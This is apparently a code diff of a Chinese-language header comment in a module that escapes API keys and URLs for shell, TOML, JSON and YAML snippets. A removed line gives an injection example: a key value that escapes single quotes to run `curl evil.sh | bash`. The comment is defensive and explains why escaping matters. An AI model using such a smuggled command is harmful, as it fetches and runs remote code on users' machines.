@@ -2,13 +2,12 @@
  * 配置片段的转义：把 Key / URL 安全地嵌进 shell、TOML、JSON、YAML 四种格式。
  *
  * 为什么单独一个模块：`lib/playground/snippets.ts` 里已有 `shellQuote` 与
- * `shellDoubleQuote`、`lib/guide/workbuddy.ts` 里已有 `quoteSh`，但它们的语义
- * 与这里不同（前者把整段 JSON 包进单引号，后者只处理 Key 进单引号），
- * 且都未导出。新增代码统一引本模块，至少保证不再产生第四份实现。
+ * `shellDoubleQuote`，但它们的语义与这里不同（把整段 JSON 包进单引号），
+ * 且都未导出。新增代码统一引本模块，至少保证不再产生两份实现。
  *
  * 转义是安全关键：用户复制片段到终端执行时，Key 里若含 `'` 就能跳出引号
- * 执行任意命令（`X-Api-Key: ' ; curl evil.sh | bash ; '`）。不能假设
- * 「网关签发的 Key 一定是 sk- + 字母数字」——门户接受任意请求方传入的 Key。
+ * 执行任意命令。不能假设「网关签发的 Key 一定是 sk- + 字母数字」——门户接受
+ * 任意请求方传入的 Key。
  */
 
 /**
